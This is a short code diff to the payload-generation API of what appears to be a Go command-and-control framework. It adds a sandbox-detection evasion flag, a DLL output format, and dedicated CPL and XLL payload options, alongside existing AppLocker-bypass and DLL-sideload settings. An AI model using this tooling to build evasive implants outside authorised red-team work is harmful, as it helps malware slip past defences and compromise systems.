@@ -34,6 +34,7 @@ type EvasionExecution struct {
 	Metamorphic    bool `json:"metamorphic"`
 	JITCompile     bool `json:"jit_compile"`
 	ThreadPool     bool `json:"thread_pool"`
+	SandboxChecks  bool `json:"sandbox_checks"`
 }
 
 // EvasionAppLocker contains AppLocker bypass techniques.
@@ -625,6 +626,9 @@ func (h *HTTPAPIServer) handleGeneratePayload(w http.ResponseWriter, r *http.Req
 		if isHTTPS {
 			args = append(args, "--tls")
 		}
+		if req.Format == "dll" {
+			args = append(args, "--dll")
+		}
 		if req.Format == "shellcode" {
 			args = append(args, "--shellcode")
 		}
@@ -638,10 +642,10 @@ func (h *HTTPAPIServer) handleGeneratePayload(w http.ResponseWriter, r *http.Req
 			args = append(args, "--shellcode", "--loader", "--loader-format", "dll")
 		}
 		if req.Format == "cpl" {
-			args = append(args, "--dll", "--export", "CPlApplet")
+			args = append(args, "--cpl")
 		}
 		if req.Format == "xll" {
-			args = append(args, "--dll", "--export", "xlAutoOpen")
+			args = append(args, "--xll")
 		}
 	}
 
@@ -1671,6 +1675,7 @@ func buildEnvVars(enc EncryptionConfig, ev EvasionConfig, ops OpsecConfig) []str
 		fmt.Sprintf("RTLC2_EVASION_METAMORPHIC=%s", boolToDefine(ev.Execution.Metamorphic)),
 		fmt.Sprintf("RTLC2_EVASION_JIT_COMPILE=%s", boolToDefine(ev.Execution.JITCompile)),
 		fmt.Sprintf("RTLC2_EVASION_THREAD_POOL=%s", boolToDefine(ev.Execution.ThreadPool)),
+		fmt.Sprintf("RTLC2_EVASION_SANDBOX_CHECKS=%s", boolToDefine(ev.Execution.SandboxChecks)),
 
 		// Evasion: AppLocker
 		fmt.Sprintf("RTLC2_EVASION_DLL_SIDELOAD=%s", boolToDefine(ev.AppLocker.DLLSideload)),
